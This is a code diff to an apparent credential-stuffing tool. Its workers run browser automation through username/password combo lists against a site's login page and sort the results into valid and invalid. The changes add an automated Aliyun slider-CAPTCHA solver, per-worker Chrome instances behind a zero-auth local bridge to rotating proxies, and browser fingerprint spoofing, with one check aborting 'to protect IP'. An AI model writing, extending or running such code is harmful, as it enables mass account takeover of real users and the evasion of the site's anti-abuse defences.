@@ -439,6 +439,31 @@ def _cleanup_cdp_proc(pid: int | None):
     if ud_dir:
         shutil.rmtree(ud_dir, ignore_errors=True)
 
+async def _close_cdp_browser(b_obj) -> None:
+    """Close a clean-Chrome CDP handle, its Chromium process tree, temp profile, and Playwright driver."""
+    global _driver_pid, _pw_instance
+    if b_obj is None:
+        return
+    meta_pid, meta_pw = _BROWSER_META.pop(b_obj, (None, None))
+    with contextlib.suppress(BaseException):
+        await asyncio.wait_for(b_obj.close(), timeout=4.0)
+    if meta_pid:
+        _cleanup_cdp_proc(meta_pid)
+        _kill_pid_tree(meta_pid)
+        _driver_pids.discard(meta_pid)
+        if _driver_pid == meta_pid:
+            _driver_pid = None
+    if meta_pw is not None:
+        with contextlib.suppress(BaseException):
+            await asyncio.wait_for(meta_pw.stop(), timeout=3.0)
+        if meta_pw in _pw_instances:
+            _pw_instances.remove(meta_pw)
+        if _pw_instance is meta_pw:
+            _pw_instance = None
+
+def _is_cdp_non_incognito_browser(b_obj) -> bool:
+    return bool(_USING_PATCHRIGHT and not _PLAT['is_termux_native'] and b_obj is not None and b_obj in _BROWSER_META)
+
 def _alloc_free_port() -> int:
     with socket.socket(socket.AF_INET, socket.SOCK_STREAM) as s:
         s.bind(('127.0.0.1', 0))
@@ -2774,7 +2799,16 @@ async def _solve_waf_impl(page, ctx, drag_lock: asyncio.Lock | None = None, brin
 
     verdict_q: list[str] = []
     verdict_evt = asyncio.Event()
+    ver_req_evt = asyncio.Event()
     attempt_gen = [-1]
+
+    def _on_waf_req(req):
+        try:
+            u_low = (getattr(req, 'url', '') or '').lower()
+            if attempt_gen[0] >= 0 and ('verify' in u_low or 'nocaptcha' in u_low or 'analyze' in u_low):
+                ver_req_evt.set()
+        except Exception:
+            pass
 
     async def _on_waf_resp(resp):
         try:
@@ -2805,7 +2839,10 @@ async def _solve_waf_impl(page, ctx, drag_lock: asyncio.Lock | None = None, brin
         except Exception:
             pass
 
-    page.on("response", _on_waf_resp)
+    has_req_ev = hasattr(page, 'on')
+    if has_req_ev:
+        page.on("request", _on_waf_req)
+        page.on("response", _on_waf_resp)
     try:
         def _next_mult(cur_m: float, vc: str = '') -> float:
             if _USING_PATCHRIGHT:
@@ -2860,6 +2897,7 @@ async def _solve_waf_impl(page, ctx, drag_lock: asyncio.Lock | None = None, brin
             attempt_gen[0] = _try_idx
             verdict_q.clear()
             verdict_evt.clear()
+            ver_req_evt.clear()
             async def _do_drag():
                 nonlocal box
                 if bring_front:
@@ -2895,18 +2933,19 @@ async def _solve_waf_impl(page, ctx, drag_lock: asyncio.Lock | None = None, brin
             if not drag_ok:
                 mult = _next_mult(mult)
                 continue
+            _drag_done_t = time.monotonic()
             still = True
             t001_seen = False
-            if _USING_PATCHRIGHT and not verdict_q:
-                # If knob snapped back left immediately (never reached track end), skip dead verdict wait.
+            if _USING_PATCHRIGHT and not verdict_q and not ver_req_evt.is_set():
+                # Only skip wait if verify.captcha never fired and knob snapped back left.
                 await asyncio.sleep(0.25)
-                if not verdict_q:
+                if not verdict_q and not ver_req_evt.is_set():
                     try:
                         _b_post = await page.evaluate(_SLIDER_BOX_JS)
                         _st_post = await page.evaluate(_SLIDER_STATE_JS)
                         if _b_post and _st_post and _st_post.get('vis') and not _st_post.get('failed') and (_b_post['x'] - _b_post['tx']) < 15:
                             await asyncio.sleep(0.15)
-                            if not verdict_q:
+                            if not verdict_q and not ver_req_evt.is_set():
                                 mult = _next_mult(mult)
                                 continue
                     except Exception:
@@ -2949,6 +2988,10 @@ async def _solve_waf_impl(page, ctx, drag_lock: asyncio.Lock | None = None, brin
                             pass
                     still = True
                     break
+                if _USING_PATCHRIGHT and not ver_req_evt.is_set() and not verdict_q and not t001_seen and (time.monotonic() - _drag_done_t) >= 2.2:
+                    still = True
+                    mult = _next_mult(mult)
+                    break
                 if t001_seen:
                     await asyncio.sleep(0.08)
             if (not still) or t001_seen:
@@ -2961,10 +3004,11 @@ async def _solve_waf_impl(page, ctx, drag_lock: asyncio.Lock | None = None, brin
             if not verdict_q:
                 mult = _next_mult(mult)
     finally:
-        try:
-            page.remove_listener("response", _on_waf_resp)
-        except Exception:
-            pass
+        for _ev_w, _fn_w in (("request", _on_waf_req), ("response", _on_waf_resp)):
+            try:
+                page.remove_listener(_ev_w, _fn_w)
+            except Exception:
+                pass
 
     if not _TUI_ACTIVE:
         clear_line()
@@ -4314,14 +4358,14 @@ def _build_proxy_host_resolver_rules() -> str:
 # ── Smart Browser Launcher (CloakBrowser Keyless / Termux / System Chromium) ─
 _CB_BIN_READY = False
 
-async def launch_browser_smart(headless=True, humanize=True):
+async def launch_browser_smart(headless=True, humanize=True, proxy_server: str = ''):
     global _LAUNCH_LOCK
     if _LAUNCH_LOCK is None:
         _LAUNCH_LOCK = asyncio.Lock()
     async with _LAUNCH_LOCK:
-        return await _launch_browser_smart_locked(headless=headless, humanize=humanize)
+        return await _launch_browser_smart_locked(headless=headless, humanize=humanize, proxy_server=proxy_server)
 
-async def _launch_browser_smart_locked(headless=True, humanize=True):
+async def _launch_browser_smart_locked(headless=True, humanize=True, proxy_server: str = ''):
     global _driver_pid, _pw_instance, _USING_STEALTH_PATCH, _USING_PATCHRIGHT, _USING_PATCHRIGHT_LINUX, _CB_BIN_READY, _CLOAKBROWSER_AVAILABLE
     is_root = (os.name != 'nt' and hasattr(os, 'geteuid') and os.geteuid() == 0)
     _bg_kill_args = [
@@ -4398,7 +4442,11 @@ async def _launch_browser_smart_locked(headless=True, humanize=True):
             pr_args.insert(0, '--no-sandbox')
         if not _PLAT['is_win']:
             pr_args.extend(['--ignore-gpu-blocklist', '--use-gl=angle', '--use-angle=swiftshader'])
-        if PROXY_ENABLED:
+        if proxy_server:
+            pr_args.append(f'--proxy-server={proxy_server}')
+            pr_args.append('--proxy-bypass-list=<-loopback>')
+            pr_args.append(f'--host-resolver-rules={_build_proxy_host_resolver_rules()}')
+        elif PROXY_ENABLED:
             pr_args.append('--proxy-bypass-list=<-loopback>')
             pr_args.append(f'--host-resolver-rules={_build_proxy_host_resolver_rules()}')
         eff_headless = headless
@@ -4925,66 +4973,85 @@ async def do_login_via_browser(page, ctx, user: str, passw: str, wid: int = 0, w
                     return 'INVALID', {'message': 'Client_InvalidLengthOrFormat'}
                 vue_submitted = (vue_res == 'OK')
 
+        _skip_initial_submit = False
         if not vue_submitted:
-            inputs = await page.query_selector_all('input')
-            if len(inputs) < 2:
-                return 'ERR', {'message': 'input_elements_not_found'}
-            email_input = await page.query_selector('input[type="text"], input[type="email"]') or inputs[0]
-            pwd_input = await page.query_selector('input[type="password"]') or inputs[1]
             if _USING_PATCHRIGHT:
-                if hasattr(page, 'wait_for_load_state'):
-                    with contextlib.suppress(Exception):
-                        await page.wait_for_load_state('networkidle', timeout=5000)
-                await email_input.fill(user)
-                await pwd_input.fill(passw)
-                await asyncio.sleep(0.05)
-                btn = await page.query_selector('.content-but')
-                if btn:
-                    _cls = (await btn.get_attribute('class')) or ''
-                    if 'content-but-no' in _cls:
-                        return 'INVALID', {'message': 'Client_InvalidLengthOrFormat'}
-                    await btn.click()
+                try:
+                    _st_pre_f = await page.evaluate(_SLIDER_STATE_JS)
+                    if _st_pre_f and _st_pre_f.get('vis'):
+                        api_result["had_waf"] = True
+                        _skip_initial_submit = True
+                except Exception:
+                    pass
+            if not _skip_initial_submit:
+                inputs = await page.query_selector_all('input')
+                if len(inputs) < 2:
+                    return 'ERR', {'message': 'input_elements_not_found'}
+                email_input = await page.query_selector('input[type="text"], input[type="email"]') or inputs[0]
+                pwd_input = await page.query_selector('input[type="password"]') or inputs[1]
+                if _USING_PATCHRIGHT:
+                    if (not getattr(page, '_obv_warmed', False)) and hasattr(page, 'wait_for_load_state'):
+                        with contextlib.suppress(Exception):
+                            await page.wait_for_load_state('networkidle', timeout=5000)
+                    await email_input.fill(user)
+                    await pwd_input.fill(passw)
+                    await asyncio.sleep(0.05)
+                    btn = await page.query_selector('.content-but')
+                    if btn:
+                        _cls = (await btn.get_attribute('class')) or ''
+                        if 'content-but-no' in _cls:
+                            page._obv_warmed = True
+                            return 'INVALID', {'message': 'Client_InvalidLengthOrFormat'}
+                        try:
+                            await btn.click(timeout=3000)
+                        except Exception:
+                            _st_clk = await page.evaluate(_SLIDER_STATE_JS)
+                            if _st_clk and _st_clk.get('vis'):
+                                api_result["had_waf"] = True
+                                _skip_initial_submit = True
+                            else:
+                                raise
+                    else:
+                        await page.keyboard.press('Enter')
                 else:
-                    await page.keyboard.press('Enter')
-            else:
-                await email_input.click()
-                await asyncio.sleep(0.08)
-                await page.evaluate("el => { el.value = ''; }", email_input)
-                for ch in user:
-                    await page.keyboard.type(ch)
-                    await asyncio.sleep(0.01)
-                await page.evaluate("""el => {
-                    if (el) {
-                        el.dispatchEvent(new Event('input', {bubbles:true}));
-                        el.dispatchEvent(new Event('blur', {bubbles:true}));
-                    }
-                }""", email_input)
-                await asyncio.sleep(0.05)
-                await pwd_input.click()
-                await asyncio.sleep(0.08)
-                await page.evaluate("el => { el.value = ''; }", pwd_input)
-                for ch in passw:
-                    await page.keyboard.type(ch)
-                    await asyncio.sleep(0.01)
-                await page.evaluate("""el => {
-                    if (el) {
-                        el.dispatchEvent(new Event('input', {bubbles:true}));
-                        el.dispatchEvent(new Event('blur', {bubbles:true}));
-                    }
-                }""", pwd_input)
-                await asyncio.sleep(0.05)
-                btn = await page.query_selector('.content-but')
-                if btn: await btn.click()
-                else: await page.keyboard.press('Enter')
+                    await email_input.click()
+                    await asyncio.sleep(0.08)
+                    await page.evaluate("el => { el.value = ''; }", email_input)
+                    for ch in user:
+                        await page.keyboard.type(ch)
+                        await asyncio.sleep(0.01)
+                    await page.evaluate("""el => {
+                        if (el) {
+                            el.dispatchEvent(new Event('input', {bubbles:true}));
+                            el.dispatchEvent(new Event('blur', {bubbles:true}));
+                        }
+                    }""", email_input)
+                    await asyncio.sleep(0.05)
+                    await pwd_input.click()
+                    await asyncio.sleep(0.08)
+                    await page.evaluate("el => { el.value = ''; }", pwd_input)
+                    for ch in passw:
+                        await page.keyboard.type(ch)
+                        await asyncio.sleep(0.01)
+                    await page.evaluate("""el => {
+                        if (el) {
+                            el.dispatchEvent(new Event('input', {bubbles:true}));
+                            el.dispatchEvent(new Event('blur', {bubbles:true}));
+                        }
+                    }""", pwd_input)
+                    await asyncio.sleep(0.05)
+                    btn = await page.query_selector('.content-but')
+                    if btn: await btn.click()
+                    else: await page.keyboard.press('Enter')
 
         # 3. Fast client-validation + early slider check (avoid 8.5s blind sleep if frontend slider popped before POST)
-        if not req_sent.is_set() and not resp_event.is_set():
+        if not _skip_initial_submit and not req_sent.is_set() and not resp_event.is_set():
             try:
                 await asyncio.wait_for(req_sent.wait(), timeout=1.5)
             except asyncio.TimeoutError:
                 pass
-        _early_slider = False
-        if not req_sent.is_set() and not resp_event.is_set() and not api_result["json"] and not api_result["had_waf"] and not api_result["proxy_err"]:
+        _early_slider = bool(_skip_initial_submit)
+        if not _early_slider and not req_sent.is_set() and not resp_event.is_set() and not api_result["json"] and not api_result["had_waf"] and not api_result["proxy_err"]:
             try:
                 if await page.evaluate(_client_err_js):
                     return 'INVALID', {'message': 'Client_InvalidPasswordRule'}
@@ -5103,8 +5170,11 @@ async def do_login_via_browser(page, ctx, user: str, passw: str, wid: int = 0, w
                             }""")
                             btn = await page.query_selector('.content-but')
                             if btn:
-                                await btn.click()
-                                did_resubmit = True
+                                try:
+                                    await btn.click(timeout=3000)
+                                    did_resubmit = True
+                                except Exception:
+                                    did_resubmit = False
                             else:
                                 await page.keyboard.press('Enter')
                                 did_resubmit = True
@@ -5160,6 +5230,8 @@ async def do_login_via_browser(page, ctx, user: str, passw: str, wid: int = 0, w
             res_json['decrypted_data'] = res_json['data']
 
         kind = classify(res_json)
+        if req_sent.is_set() or res_json:
+            page._obv_warmed = True
         if isinstance(res_json, dict) and drag_count > 0:
             res_json['_waf_drag'] = drag_count
         return kind, res_json
@@ -6038,13 +6110,17 @@ def _is_blocked_url(low_url: str) -> bool:
 class _LocalMeteringProxy:
     """Localhost HTTP CONNECT forwarder that enforces TCP-level host blocking and counts exact upstream TX+RX wire bytes."""
 
-    def __init__(self) -> None:
+    def __init__(self, *, enforce_allowlist: bool = True, allow_cdn_direct: bool = True, track_stats: bool = True) -> None:
         self.port: int = 0
         self.local_pass: str = secrets.token_hex(6)
+        self.enforce_allowlist: bool = bool(enforce_allowlist)
+        self.allow_cdn_direct: bool = bool(allow_cdn_direct)
+        self.track_stats: bool = bool(track_stats)
         self._slots: dict[str, dict] = {}
         self._slot_writers: dict[str, set] = {}
         self._next_idx: int = 1
         self._server: asyncio.AbstractServer | None = None
+        self._bridges: dict[int, asyncio.AbstractServer] = {}
         self._tasks: set[asyncio.Task] = set()
         self.tx_bytes: int = 0
         self.rx_bytes: int = 0
@@ -6178,6 +6254,31 @@ class _LocalMeteringProxy:
             for h, v in rows
         ]
 
+    async def open_zero_auth_port(self, slot_user: str) -> int:
+        """Open a localhost zero-auth HTTP proxy listener bound to `slot_user` (for Chrome --proxy-server)."""
+        if slot_user not in self._slots:
+            raise ValueError(f"Unknown proxy slot: {slot_user}")
+        def _on_bridge_client(reader: asyncio.StreamReader, writer: asyncio.StreamWriter) -> None:
+            t = asyncio.create_task(self._handle_client(reader, writer, fixed_slot=slot_user))
+            self._tasks.add(t)
+            t.add_done_callback(self._tasks.discard)
+        srv = await asyncio.start_server(_on_bridge_client, '127.0.0.1', 0)
+        bport = int(srv.sockets[0].getsockname()[1])
+        self._bridges[bport] = srv
+        return bport
+
+    def close_zero_auth_port(self, bport: int | None, remove_slot_user: str = '') -> None:
+        if bport:
+            srv = self._bridges.pop(int(bport), None)
+            if srv is not None:
+                with contextlib.suppress(Exception):
+                    srv.close()
+        if remove_slot_user:
+            self._slots.pop(remove_slot_user, None)
+            for w_obj in list(self._slot_writers.pop(remove_slot_user, ()) or ()):
+                with contextlib.suppress(Exception):
+                    w_obj.close()
+
     def _add_tx(self, n: int, host: str = '') -> None:
         if n > 0:
             self.tx_bytes += n
@@ -6187,8 +6288,9 @@ class _LocalMeteringProxy:
                     rec = {'tx': 0, 'rx': 0, 'n': 0}
                     self.host_bytes[host] = rec
                 rec['tx'] += n
-            stats['bytes_tx'] = self.tx_bytes
-            stats['bytes_used'] = self.tx_bytes + self.rx_bytes
+            if self.track_stats:
+                stats['bytes_tx'] = self.tx_bytes
+                stats['bytes_used'] = self.tx_bytes + self.rx_bytes
 
     def _add_rx(self, n: int, host: str = '') -> None:
         if n > 0:
@@ -6199,8 +6301,9 @@ class _LocalMeteringProxy:
                     rec = {'tx': 0, 'rx': 0, 'n': 0}
                     self.host_bytes[host] = rec
                 rec['rx'] += n
-            stats['bytes_rx'] = self.rx_bytes
-            stats['bytes_used'] = self.tx_bytes + self.rx_bytes
+            if self.track_stats:
+                stats['bytes_rx'] = self.rx_bytes
+                stats['bytes_used'] = self.tx_bytes + self.rx_bytes
 
     async def _dial_socks5_upstream(
         self, up: dict, t_host: str, t_port: int, host_key: str
@@ -6302,7 +6405,7 @@ class _LocalMeteringProxy:
         self._tasks.add(t)
         t.add_done_callback(self._tasks.discard)
 
-    async def _handle_client(self, reader: asyncio.StreamReader, writer: asyncio.StreamWriter) -> None:
+    async def _handle_client(self, reader: asyncio.StreamReader, writer: asyncio.StreamWriter, fixed_slot: str = '') -> None:
         up_w: asyncio.StreamWriter | None = None
         slot_u = ''
         try:
@@ -6328,7 +6431,10 @@ class _LocalMeteringProxy:
                     hdrs[k.strip().lower()] = v.strip()
             auth_v = hdrs.get('proxy-authorization', '')
             up = None
-            if auth_v.lower().startswith('basic '):
+            if fixed_slot:
+                slot_u = fixed_slot
+                up = self._slots.get(fixed_slot)
+            elif auth_v.lower().startswith('basic '):
                 try:
                     raw_c = base64.b64decode(auth_v.split(None, 1)[1].strip()).decode('utf-8')
                     u_in, p_in = raw_c.split(':', 1)
@@ -6357,13 +6463,13 @@ class _LocalMeteringProxy:
                 except ValueError:
                     pass
             t_host_key = (t_host or '').strip().strip('[]').rstrip('.').lower()
-            if _is_blocked_host_only(t_host_key) or not _is_metered_allowed_host(t_host_key):
+            if self.enforce_allowlist and (_is_blocked_host_only(t_host_key) or not _is_metered_allowed_host(t_host_key)):
                 writer.write(b'HTTP/1.1 403 Forbidden\r\nConnection: close\r\n\r\n')
                 await writer.drain()
                 return
             direct_cdn = False
             up_r = None
-            if t_host_key in _METERED_CDN_DIRECT_HOSTS:
+            if self.allow_cdn_direct and t_host_key in _METERED_CDN_DIRECT_HOSTS:
                 try:
                     up_r, up_w = await asyncio.wait_for(asyncio.open_connection(t_host_key, t_port), timeout=4.0)
                     direct_cdn = True
@@ -6470,6 +6576,10 @@ class _LocalMeteringProxy:
             except Exception:
                 pass
             self._server = None
+        for b_srv in list(self._bridges.values()):
+            with contextlib.suppress(Exception):
+                b_srv.close()
+        self._bridges.clear()
         for t in list(self._tasks):
             t.cancel()
         if self._tasks:
@@ -6478,6 +6588,38 @@ class _LocalMeteringProxy:
 
 
 _METER_PROXY: _LocalMeteringProxy | None = None
+_PROXY_BRIDGE: _LocalMeteringProxy | None = None
+
+async def _get_proxy_bridge() -> _LocalMeteringProxy:
+    global _PROXY_BRIDGE
+    if _PROXY_BRIDGE is None:
+        _PROXY_BRIDGE = _LocalMeteringProxy(enforce_allowlist=False, allow_cdn_direct=False, track_stats=False)
+        await _PROXY_BRIDGE.start()
+    return _PROXY_BRIDGE
+
+async def _open_cdp_proxy_bridge(px_conf: dict) -> tuple[str, tuple[_LocalMeteringProxy, int, str]]:
+    """Return ('http://127.0.0.1:<port>', cleanup_ref) so non-incognito Chrome --proxy-server needs no auth prompt."""
+    if _is_metered_slot_url(px_conf) and _METER_PROXY is not None:
+        su = px_conf.get('username') or ''
+        if su in _METER_PROXY._slots:
+            bp = await _METER_PROXY.open_zero_auth_port(su)
+            return f"http://127.0.0.1:{bp}", (_METER_PROXY, bp, '')
+    srv = px_conf.get('server') or ''
+    sp = urllib.parse.urlsplit(srv)
+    sch = sp.scheme or 'http'
+    h_raw = sp.hostname or ''
+    h_fmt = f"[{h_raw}]" if ':' in h_raw else h_raw
+    port_s = f":{sp.port}" if sp.port else ''
+    u = px_conf.get('username') or ''
+    p = px_conf.get('password') or ''
+    cred = f"{urllib.parse.quote(u, safe='')}:{urllib.parse.quote(p, safe='')}@" if (u or p) else ''
+    raw_up = f"{sch}://{cred}{h_fmt}{port_s}"
+    pb = await _get_proxy_bridge()
+    loc_u = pb.register_slot(raw_up)
+    loc_p = parse_proxy(loc_u) or {}
+    loc_slot = loc_p.get('username') or ''
+    bp = await pb.open_zero_auth_port(loc_slot)
+    return f"http://127.0.0.1:{bp}", (pb, bp, loc_slot)
 _LOGIN_PAGE_NORM = LOGIN_PAGE.split('?', 1)[0].rstrip('/').lower()
 
 _ROUTE_RE = re.compile(
@@ -6769,7 +6911,8 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                      wave_limit: int = 0, wave_idx: int = 0, vpn_coord=None,
                      valid_lookup_q: asyncio.Queue | None = None,
                      tabs_per_ctx: int = 0, shared_browser: bool = True,
-                     err_retry_map: dict | None = None):
+                     err_retry_map: dict | None = None,
+                     cdp_non_incognito: bool = False):
     """
     1/2/3-tab worker per browser context with Direct Vue Bridge + Aliyun slider solver.
     """
@@ -6780,8 +6923,12 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
         _is_metered_slot_url(base_proxy_info)
         or (not base_proxy_info and pool and all(_is_metered_slot_url(p) for p in pool))
     )
-    n_tabs           = 1 if is_metered_slot else max(1, min(6, int(tabs_per_ctx or (2 if TWO_TAB else 1))))
+    _req_tabs        = int(tabs_per_ctx or (2 if TWO_TAB else 1))
+    n_tabs           = max(1, min(2 if is_metered_slot else 6, _req_tabs))
     ctx              = None
+    owned_cdp_b      = None
+    owned_bridge_ref = None
+    _use_cdp_def     = bool(cdp_non_incognito or _is_cdp_non_incognito_browser(browser))
     pages: list      = [None] * n_tabs
     cur_browser      = browser
     pool_idx         = (wid + wave_idx * 7) % max(len(pool), 1)
@@ -6817,7 +6964,7 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                 pass
 
     async def _close_ctx():
-        nonlocal ctx, slider_cleared, ctx_counted, held_proxy_srv, ctx_waf_hits, ctx_ok_streak
+        nonlocal ctx, owned_cdp_b, owned_bridge_ref, slider_cleared, ctx_counted, held_proxy_srv, ctx_waf_hits, ctx_ok_streak
         try:
             for ti in range(len(pages) - 1, -1, -1):
                 await _cleanup_page(pages[ti], close_page=False)
@@ -6828,12 +6975,26 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                         await asyncio.wait_for(ctx.unroute_all(behavior='ignoreErrors'), timeout=2.0)
                 except Exception:
                     pass
+                if owned_cdp_b is None:
+                    try:
+                        await asyncio.wait_for(ctx.close(), timeout=5.0)
+                    except Exception:
+                        pass
+            if owned_cdp_b is not None:
                 try:
-                    await asyncio.wait_for(ctx.close(), timeout=5.0)
+                    await _close_cdp_browser(owned_cdp_b)
+                except Exception:
+                    pass
+            if owned_bridge_ref is not None:
+                try:
+                    _pb_obj, _pb_port, _pb_slot = owned_bridge_ref
+                    _pb_obj.close_zero_auth_port(_pb_port, remove_slot_user=_pb_slot)
                 except Exception:
                     pass
         finally:
             ctx = None
+            owned_cdp_b = None
+            owned_bridge_ref = None
             for ti in range(len(pages)):
                 pages[ti] = None
             slider_cleared = False
@@ -6881,6 +7042,8 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
             await p.route("**/*" if _METER_PROXY is not None else _ROUTE_RE, _route_filter)
         _nav_ms = 25000 if _METER_PROXY is not None else 15000
         p.set_default_timeout(_nav_ms)
+        with contextlib.suppress(Exception):
+            p._obv_warmed = False
         goto_resp = await p.goto(LOGIN_PAGE, wait_until="domcontentloaded", timeout=_nav_ms)
         if not TRACK_BYTES and _METER_PROXY is None and goto_resp is not None:
             try:
@@ -6891,7 +7054,7 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
 
     async def open_context_and_page(max_attempts: int = 0, rotate_ip: bool = False) -> bool:
         """Open a new context on sticky proxy + navigate to login page."""
-        nonlocal worker_epoch, ctx_vpn_epoch, ctx, rot_user_info, cur_proxy_info, pool_idx, slider_cleared, ctx_counted, cur_browser, held_proxy_srv, _last_ctx_err
+        nonlocal worker_epoch, ctx_vpn_epoch, ctx, owned_cdp_b, owned_bridge_ref, rot_user_info, cur_proxy_info, pool_idx, slider_cleared, ctx_counted, cur_browser, held_proxy_srv, _last_ctx_err
         if max_attempts <= 0:
             max_attempts = 2 if is_metered_slot else 4
         prev_pk = _proxy_key(cur_proxy_info) if cur_proxy_info else None
@@ -6924,7 +7087,7 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
 
         _eff_wave_refresh = 3000 if (_METER_PROXY is not None) else WAVE_REFRESH_EVERY
         _recycle_chk = max(_eff_wave_refresh, NUM_CONTEXTS * 120)
-        if browser_state is not None:
+        if (not _use_cdp_def) and browser_state is not None:
             if not browser_state['gate'].is_set():
                 t_lk = time.monotonic()
                 try:
@@ -7147,23 +7310,8 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                     ctx_counted = True
                     browser_state['active'] += 1
                     browser_state['zero_evt'].clear()
-                b = await ensure_browser() if ensure_browser else cur_browser
-                try:
-                    if hasattr(b, 'is_connected') and not b.is_connected() and ensure_browser:
-                        b = await ensure_browser(force_relaunch=True, stale_browser=b)
-                except Exception:
-                    if ensure_browser:
-                        b = await ensure_browser(force_relaunch=True, stale_browser=b)
-                cur_browser = b
 
                 ctx_opts = {}
-                if not _USING_PATCHRIGHT:
-                    ctx_opts['has_touch'] = bool(_PLAT['is_android'] or _PLAT['is_termux_native'])
-                    ctx_opts['service_workers'] = 'block'
-                if _USING_PATCHRIGHT_LINUX:
-                    _cmaj = _detect_chrome_major(_find_google_chrome() or 'google-chrome')
-                    ctx_opts['user_agent'] = f"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/{_cmaj}.0.0.0 Safari/537.36"
-                    ctx_opts['locale'] = 'en-US'
                 if cur_proxy_info and cur_proxy_info.get('username'):
                     rot_user_info = await rotated_user_async(
                         cur_proxy_info['username'],
@@ -7186,30 +7334,56 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                         raise RuntimeError("PROXY_ENABLED=True but context proxy missing — aborting to protect IP")
 
                 t_ctx0 = time.monotonic()
-                _ctx_task = asyncio.create_task(b.new_context(**ctx_opts))
-                try:
-                    ctx = await asyncio.wait_for(_ctx_task, timeout=12.0)
-                except asyncio.TimeoutError:
-                    def _cleanup_leaked_ctx(fut):
-                        try:
-                            leaked = fut.result()
-                            if leaked is not None:
-                                _track_bg_task(leaked.close())
-                        except BaseException:
-                            pass
-                    if _ctx_task.done():
-                        _cleanup_leaked_ctx(_ctx_task)
-                    else:
-                        _ctx_task.add_done_callback(_cleanup_leaked_ctx)
-                    raise
-                # Patchright+Chrome Aliyun Captcha fails (F001/F008) whenever route() intercepts network;
-                # _LocalMeteringProxy handles host allowlist and TCP byte metering at the socket layer.
-                if (not _USING_PATCHRIGHT) and hasattr(ctx, 'route'):
-                    await ctx.route("**/*", _route_filter)
+                if _use_cdp_def:
+                    px_srv_arg = ''
+                    if PROXY_ENABLED:
+                        px_srv_arg, owned_bridge_ref = await _open_cdp_proxy_bridge(ctx_opts['proxy'])
+                    cdp_b = await launch_browser_smart(headless=HEADLESS, humanize=True, proxy_server=px_srv_arg)
+                    owned_cdp_b = cdp_b
+                    b = cur_browser = cdp_b
+                    if not cdp_b.contexts:
+                        raise RuntimeError("Chrome CDP default context unavailable")
+                    ctx = cdp_b.contexts[0]
+                else:
+                    b = await ensure_browser() if ensure_browser else cur_browser
                     try:
-                        ctx._route_installed = True
+                        if hasattr(b, 'is_connected') and not b.is_connected() and ensure_browser:
+                            b = await ensure_browser(force_relaunch=True, stale_browser=b)
                     except Exception:
-                        pass
+                        if ensure_browser:
+                            b = await ensure_browser(force_relaunch=True, stale_browser=b)
+                    cur_browser = b
+                    if not _USING_PATCHRIGHT:
+                        ctx_opts['has_touch'] = bool(_PLAT['is_android'] or _PLAT['is_termux_native'])
+                        ctx_opts['service_workers'] = 'block'
+                    if _USING_PATCHRIGHT_LINUX:
+                        _cmaj = _detect_chrome_major(_find_google_chrome() or 'google-chrome')
+                        ctx_opts['user_agent'] = f"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/{_cmaj}.0.0.0 Safari/537.36"
+                        ctx_opts['locale'] = 'en-US'
+                    _ctx_task = asyncio.create_task(b.new_context(**ctx_opts))
+                    try:
+                        ctx = await asyncio.wait_for(_ctx_task, timeout=12.0)
+                    except asyncio.TimeoutError:
+                        def _cleanup_leaked_ctx(fut):
+                            try:
+                                leaked = fut.result()
+                                if leaked is not None:
+                                    _track_bg_task(leaked.close())
+                            except BaseException:
+                                pass
+                        if _ctx_task.done():
+                            _cleanup_leaked_ctx(_ctx_task)
+                        else:
+                            _ctx_task.add_done_callback(_cleanup_leaked_ctx)
+                        raise
+                    # Patchright+Chrome Aliyun Captcha fails (F001/F008) whenever route() intercepts network;
+                    # _LocalMeteringProxy handles host allowlist and TCP byte metering at the socket layer.
+                    if (not _USING_PATCHRIGHT) and hasattr(ctx, 'route'):
+                        await ctx.route("**/*", _route_filter)
+                        try:
+                            ctx._route_installed = True
+                        except Exception:
+                            pass
                 win_spoof_js = (
                     "try { Object.defineProperty(navigator, 'platform', { get: () => 'Win32' }); } catch(_) {} "
                     "try { const _patchWgl = (Cls) => { if (!Cls || !Cls.prototype) return; const _orig = Cls.prototype.getParameter; "
@@ -7231,7 +7405,10 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                 )
                 stats['proxy_ctx'] += 1
                 ctx_vpn_epoch = vpn_coord.epoch if vpn_coord else 0
-                pages[0] = await asyncio.wait_for(ctx.new_page(), timeout=10.0)
+                if owned_cdp_b is not None and ctx.pages:
+                    pages[0] = ctx.pages[0]
+                else:
+                    pages[0] = await asyncio.wait_for(ctx.new_page(), timeout=10.0)
                 await _attach_page(pages[0])
                 _ctx_dt = time.monotonic() - t_ctx0
                 if _ctx_dt >= 4.0:
@@ -7450,6 +7627,8 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                 p_tgt = pages[target_tab] if (0 <= target_tab < len(pages) and pages[target_tab] is not None) else pages[0]
                 if p_tgt is not None:
                     try:
+                        with contextlib.suppress(Exception):
+                            p_tgt._obv_warmed = False
                         await p_tgt.goto(LOGIN_PAGE, wait_until="domcontentloaded", timeout=12000)
                         slider_cleared = False
                         if await ensure_slider_cleared(target_page=p_tgt):
@@ -7755,16 +7934,17 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                                                 with contextlib.suppress(asyncio.TimeoutError, Exception):
                                                     await asyncio.wait_for(ctx_cond.wait_for(lambda: inflight_tabs == 0), timeout=8.0)
                                         await _close_ctx()
-                                        if browser_state is not None:
-                                            browser_state['gate'].clear()
-                                        try:
+                                        if (not _use_cdp_def):
                                             if browser_state is not None:
-                                                with contextlib.suppress(asyncio.TimeoutError, Exception):
-                                                    await asyncio.wait_for(browser_state['zero_evt'].wait(), timeout=5.0)
-                                            cur_browser = await ensure_browser(force_relaunch=True, stale_browser=cur_browser)
-                                        finally:
-                                            if browser_state is not None:
-                                                browser_state['gate'].set()
+                                                browser_state['gate'].clear()
+                                            try:
+                                                if browser_state is not None:
